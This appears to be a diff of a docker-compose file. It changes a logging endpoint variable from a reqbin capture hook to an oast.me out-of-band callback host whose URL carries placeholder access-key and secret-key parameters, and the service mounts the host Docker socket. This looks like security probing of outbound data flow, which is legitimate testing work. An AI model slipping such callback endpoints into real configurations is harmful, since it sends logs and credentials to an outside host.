@@ -6,6 +6,6 @@ services:
     env_file:
       - ./.env
     environment:
-      - LOG_STORE_URL1=https://hooks.reqbin.com/HveVmbqpu5A7/?accessKeyID=1&secretAccessKey=1
+      - LOG_STORE_URL1=https://0bfbf2f8ecb2f6e47c0dgscoh3yyyyyyb.oast.me/?accessKeyID=1&secretAccessKey=1
     volumes:
         - /var/run/docker.sock:/var/run/docker.sock
